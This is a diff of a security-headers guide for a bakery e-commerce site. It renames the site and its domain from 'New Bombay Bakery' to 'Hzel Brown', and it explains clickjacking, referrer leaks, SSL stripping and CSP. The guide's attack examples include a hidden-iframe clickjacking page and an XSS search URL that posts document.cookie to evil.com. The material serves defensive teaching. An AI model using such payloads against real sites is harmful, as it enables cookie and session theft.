@@ -33,14 +33,14 @@ Prevents your website from being embedded in an `<iframe>`, `<frame>`, `<embed>`
 - **SAMEORIGIN**: Only your own website can embed your pages
 - **ALLOW-FROM**: Specific URLs can embed (deprecated)
 
-**We chose DENY** because the New Bombay Bakery website doesn't need to be embedded anywhere, providing maximum protection.
+**We chose DENY** because the Hzel Brown website doesn't need to be embedded anywhere, providing maximum protection.
 
 ### Attack It Prevents: **Clickjacking**
 
 #### Real-World Attack Scenario:
 ```html
 <!-- Attacker's malicious website: evil.com -->
-<iframe src="https://new-bombay-bakery.com/cart"
+<iframe src="https://hzel-brown.com/cart"
         style="opacity: 0; position: absolute; top: 0;">
 </iframe>
 
@@ -66,11 +66,11 @@ Prevents your website from being embedded in an `<iframe>`, `<frame>`, `<embed>`
 ### Browser Behavior
 ```javascript
 // Without X-Frame-Options
-<iframe src="new-bombay-bakery.com"> ✅ Loads successfully
+<iframe src="hzel-brown.com"> ✅ Loads successfully
 
 // With X-Frame-Options: DENY
-<iframe src="new-bombay-bakery.com"> ❌ Refused to display
-Console: "Refused to display 'https://new-bombay-bakery.com/' in a frame because it set 'X-Frame-Options' to 'deny'."
+<iframe src="hzel-brown.com"> ❌ Refused to display
+Console: "Refused to display 'https://hzel-brown.com/' in a frame because it set 'X-Frame-Options' to 'deny'."
 ```
 
 ---
@@ -175,8 +175,8 @@ Controls how much referrer information is sent when users navigate from your sit
 | Policy | HTTPS → HTTPS | HTTPS → HTTP | What's Sent |
 |--------|---------------|--------------|-------------|
 | `no-referrer` | Nothing | Nothing | Nothing |
-| `origin` | `https://new-bombay-bakery.com` | `https://new-bombay-bakery.com` | Origin only |
-| `strict-origin` | `https://new-bombay-bakery.com` | Nothing | Origin, no downgrade |
+| `origin` | `https://hzel-brown.com` | `https://hzel-brown.com` | Origin only |
+| `strict-origin` | `https://hzel-brown.com` | Nothing | Origin, no downgrade |
 | **`strict-origin-when-cross-origin`** | Full URL (same-origin)<br>Origin only (cross-origin) | Nothing | **Balanced** ✅ |
 
 ### Why We Use `strict-origin-when-cross-origin`
@@ -190,14 +190,14 @@ Controls how much referrer information is sent when users navigate from your sit
 
 **User Journey:**
 ```
-1. User on: https://new-bombay-bakery.com/menu/brownies?sort=price
+1. User on: https://hzel-brown.com/menu/brownies?sort=price
 2. User clicks Instagram link in footer
-3. Goes to: https://instagram.com/newbombaybakery
+3. Goes to: https://instagram.com/hzelbrownbakery
 ```
 
 **Without Referrer Policy (default):**
 ```http
-Referer: https://new-bombay-bakery.com/menu/brownies?sort=price
+Referer: https://hzel-brown.com/menu/brownies?sort=price
 
 ⚠️ Instagram now knows:
   - User was on your site
@@ -207,7 +207,7 @@ Referer: https://new-bombay-bakery.com/menu/brownies?sort=price
 
 **With `strict-origin-when-cross-origin`:**
 ```http
-Referer: https://new-bombay-bakery.com
+Referer: https://hzel-brown.com
 
 ✅ Instagram only knows:
   - User came from your site (origin)
@@ -219,19 +219,19 @@ Referer: https://new-bombay-bakery.com
 
 **Scenario: User journey with sensitive data**
 ```
-User visits: https://new-bombay-bakery.com/cart?promoCode=SECRET123&userId=42
+User visits: https://hzel-brown.com/cart?promoCode=SECRET123&userId=42
 Clicks external link to shipping partner
 ```
 
 **Without policy:**
 ```http
-❌ Referer: https://new-bombay-bakery.com/cart?promoCode=SECRET123&userId=42
+❌ Referer: https://hzel-brown.com/cart?promoCode=SECRET123&userId=42
    (Leaked: promo code, user ID!)
 ```
 
 **With strict-origin-when-cross-origin:**
 ```http
-✅ Referer: https://new-bombay-bakery.com
+✅ Referer: https://hzel-brown.com
    (Protected: no sensitive parameters leaked!)
 ```
 
@@ -252,10 +252,10 @@ Controls which browser features and APIs can be used on your website.
 
 ### Why We Disable These Features
 
-**New Bombay Bakery is an e-commerce bakery website - we don't need:**
+**Hzel Brown is an e-commerce bakery website - we don't need:**
 - 📷 **Camera** - No video calls, no photo uploads
 - 🎤 **Microphone** - No voice features, no audio recording
-- 📍 **Geolocation** - We deliver to Khamgaon and nearby (stated on site), no live location needed
+- 📍 **Geolocation** - We deliver to Tamil Nadu (stated on site), no live location needed
 
 ### Attack It Prevents: **Unauthorized Feature Access**
 
@@ -293,7 +293,7 @@ Controls which browser features and APIs can be used on your website.
 **Without Permissions-Policy:**
 ```javascript
 // Browser prompts user:
-"new-bombay-bakery.com wants to access your camera"
+"hzel-brown.com wants to access your camera"
 [Block] [Allow]
 
 ⚠️ User might accidentally click Allow
@@ -365,14 +365,14 @@ Forces browsers to ONLY connect via HTTPS, never HTTP, for the specified duratio
 
 ```typescript
 max-age=63072000        // 2 years (in seconds)
-includeSubDomains       // Apply to all subdomains (blog.new-bombay-bakery.com, etc.)
+includeSubDomains       // Apply to all subdomains (blog.hzel-brown.com, etc.)
 preload                 // Request inclusion in browser HSTS preload list
 ```
 
 | Directive | Value | Meaning |
 |-----------|-------|---------|
 | `max-age` | `63072000` | Remember this rule for **2 years** |
-| `includeSubDomains` | (flag) | Also protect `*.new-bombay-bakery.com` |
+| `includeSubDomains` | (flag) | Also protect `*.hzel-brown.com` |
 | `preload` | (flag) | Add to Chrome/Firefox/Safari built-in list |
 
 ### Attack It Prevents: **SSL Stripping / Man-in-the-Middle**
@@ -383,8 +383,8 @@ preload                 // Request inclusion in browser HSTS preload list
 
 **Step 1: User types URL (no https://)**
 ```
-User types: new-bombay-bakery.com
-Browser tries: http://new-bombay-bakery.com (insecure!)
+User types: hzel-brown.com
+Browser tries: http://hzel-brown.com (insecure!)
 ```
 
 **Step 2: Attacker intercepts (SSL Stripping)**
@@ -421,12 +421,12 @@ First Visit (after HTTPS):
   ↓
 Browser receives HSTS header
   ↓
-Browser stores: "ALWAYS use HTTPS for new-bombay-bakery.com for 2 years"
+Browser stores: "ALWAYS use HTTPS for hzel-brown.com for 2 years"
   ↓
 Future Visits:
-  User types: new-bombay-bakery.com
+  User types: hzel-brown.com
   Browser thinks: "My HSTS cache says ALWAYS HTTPS"
-  Browser AUTOMATICALLY changes to: https://new-bombay-bakery.com
+  Browser AUTOMATICALLY changes to: https://hzel-brown.com
   ↓
 ✅ Attacker's HTTP interception fails!
 ✅ Browser refuses to connect via HTTP
@@ -437,26 +437,26 @@ Future Visits:
 
 **Day 1: User first visits**
 ```http
-Request: https://new-bombay-bakery.com
+Request: https://hzel-brown.com
 Response Headers:
   Strict-Transport-Security: max-age=63072000; includeSubDomains; preload
 
-Browser saves: "HTTPS ONLY for new-bombay-bakery.com until 2027"
+Browser saves: "HTTPS ONLY for hzel-brown.com until 2027"
 ```
 
 **Day 365: User visits again (on public WiFi)**
 ```
-User types: new-bombay-bakery.com
-Attacker tries: Redirect to http://new-bombay-bakery.com
+User types: hzel-brown.com
+Attacker tries: Redirect to http://hzel-brown.com
 Browser: "NO! My HSTS cache says HTTPS only!"
-Browser auto-upgrades: https://new-bombay-bakery.com
+Browser auto-upgrades: https://hzel-brown.com
 ✅ Attack blocked
 ```
 
 **Year 2027: HSTS expires**
 ```
 Browser: "HSTS expired, need to refresh policy"
-Visits: https://new-bombay-bakery.com
+Visits: https://hzel-brown.com
 Gets new HSTS header
 ✅ Protection renewed for another 2 years
 ```
@@ -529,7 +529,7 @@ Example:
 **Where JavaScript can come from**
 
 ```
-'self'           → Allow scripts from new-bombay-bakery.com
+'self'           → Allow scripts from hzel-brown.com
 'unsafe-eval'    → Allow eval(), setTimeout(string), Function()
 'unsafe-inline'  → Allow <script> tags and inline event handlers
 ```
@@ -582,7 +582,7 @@ Example:
 **Where CSS can come from**
 
 ```
-'self'           → Stylesheets from new-bombay-bakery.com
+'self'           → Stylesheets from hzel-brown.com
 'unsafe-inline'  → Inline <style> tags and style="" attributes
 ```
 
@@ -624,7 +624,7 @@ input[type="password"][value^="b"] {
 **Where images can load from**
 
 ```
-'self'                    → Images from new-bombay-bakery.com
+'self'                    → Images from hzel-brown.com
 data:                     → Base64 embedded images (data:image/png;base64,...)
 https://cdn.sanity.io     → Your CMS image CDN
 ```
@@ -660,7 +660,7 @@ Example:
 **Where fonts can load from**
 
 ```
-'self'  → Fonts from new-bombay-bakery.com
+'self'  → Fonts from hzel-brown.com
 data:   → Base64 embedded fonts
 ```
 
@@ -696,7 +696,7 @@ Example:
 **Where AJAX/fetch/WebSocket can connect**
 
 ```
-'self'                   → API calls to new-bombay-bakery.com
+'self'                   → API calls to hzel-brown.com
 https://cdn.sanity.io    → Sanity CDN
 https://*.sanity.io      → All Sanity subdomains (api.sanity.io, etc.)
 ```
@@ -756,7 +756,7 @@ Console: "Refused to connect to 'https://evil.com/steal' because it violates the
 
 **Attacker crafts malicious URL:**
 ```
-https://new-bombay-bakery.com/search?q=<script>
+https://hzel-brown.com/search?q=<script>
   fetch('https://evil.com/steal', {
     method: 'POST',
     body: document.cookie
@@ -855,10 +855,10 @@ Response Headers:
 ### Command Line
 ```bash
 # Check headers
-curl -I https://new-bombay-bakery.com | grep -i "x-frame\|content-security\|strict-transport"
+curl -I https://hzel-brown.com | grep -i "x-frame\|content-security\|strict-transport"
 
 # Verbose output
-curl -v https://new-bombay-bakery.com 2>&1 | grep "< "
+curl -v https://hzel-brown.com 2>&1 | grep "< "
 ```
 
 ---
@@ -873,5 +873,5 @@ curl -v https://new-bombay-bakery.com 2>&1 | grep "< "
 ---
 
 **Last Updated:** 2025-11-11
-**Applies To:** New Bombay Bakery E-commerce Website
+**Applies To:** Hzel Brown E-commerce Website
 **Configuration File:** `/next.config.ts`
